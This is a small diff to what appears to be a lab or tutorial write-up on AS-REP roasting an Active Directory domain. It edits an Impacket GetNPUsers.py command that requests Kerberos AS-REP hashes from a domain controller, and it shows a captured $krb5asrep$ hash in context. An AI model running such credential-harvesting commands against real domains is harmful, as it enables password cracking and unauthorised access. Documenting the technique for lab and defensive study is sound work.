@@ -71,11 +71,11 @@ $krb5asrep$23$debbie.alfie@CHANGE.ME:69437ad0022d1fceba798239434420f3$4d8c41a002
 ```
 
 ```
-python3 GetNPUsers.py -request -dc-ip 10.10.10.100 change.me/doreen.elana
+GetNPUsers.py -request -dc-ip 10.10.10.100 change.me/doreen.elana
 ```
 Output:
 ```
-python3 GetNPUsers.py -request -dc-ip 10.10.10.100 change.me/doreen.elana
+GetNPUsers.py -request -dc-ip 10.10.10.100 change.me/doreen.elana
 Impacket v0.9.23.dev1+20210315.121412.a16198c3 - Copyright 2020 SecureAuth Corporation
 
 Password:
